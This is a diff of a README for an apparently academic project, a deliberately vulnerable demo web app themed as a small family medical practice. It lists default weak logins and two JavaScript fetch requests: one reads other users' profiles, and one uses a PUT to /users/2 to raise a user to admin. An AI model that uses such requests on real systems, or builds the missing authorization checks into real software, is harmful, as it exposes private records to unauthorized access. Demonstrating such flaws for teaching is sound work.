@@ -1,30 +1,47 @@
-# CS4403FinalProject
+# Cedar Creek Family Medicine
+
+This project demonstrates a privilege escalation vulnerability within our backend. We themed it around a fictional small healthcare provider in middle America who isn't able to pay for strong security - thus not noticing the vulnerability. This highlights how this can affect anyone, with potentially strong damages coming from the information stored.
+
+## Authors
+
 - Ryan Nemeti
 - Nick Smith
 - Dexter Haehnichen
 
-### login info:
-admin / admin123
-alice / password
-bob / password
+## Accessing the project
 
-### terminal commands to run:
-docker compose build
-docker compose up
+### Terminal Commands
 
-### terminal commands to stop:
-docker compose down
+On first setup, run:
+- `docker compose build`
+- `docker compose up`
 
-## Commands to demonstrate vulnerability:
+Then, to stop the container, run:
+- `docker compose down`
 
-### get profile information:
+### Login Information
+
+| Username | Password |
+|---|---|
+| admin | admin123 |
+| alice | password |
+| bob | password |
+
+### Getting User Information
+
+In order to perform the exploit, run the following:
+
+```js
 fetch("/profile/{user}", {
   headers: {
     Authorization: `Bearer ${localStorage.getItem("token")}`
   }
 }).then(r => r.json()).then(console.log)
+```
 
-### escalate admin privileges:
+Then, to escalate a user to have admin permission, run the following:
+
+```js
 fetch("/users/2", {
     method: "PUT",
     headers: {
@@ -39,6 +56,7 @@ fetch("/users/2", {
 })
 .then(r => r.json())
 .then(console.log);
+```
 
 ## Vulnerability notes:
 
